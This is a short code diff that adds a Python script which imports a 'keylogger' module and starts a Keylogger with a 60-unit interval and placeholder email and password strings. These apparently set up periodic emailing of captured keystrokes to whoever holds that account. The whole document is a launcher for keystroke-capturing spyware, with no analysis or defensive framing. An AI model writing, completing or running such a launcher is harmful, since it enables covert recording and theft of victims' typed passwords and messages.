@@ -1,0 +1,4 @@
+import keylogger
+
+my_logger = keylogger.Keylogger(60, "in-email", "in-paswword")
+my_logger.start()
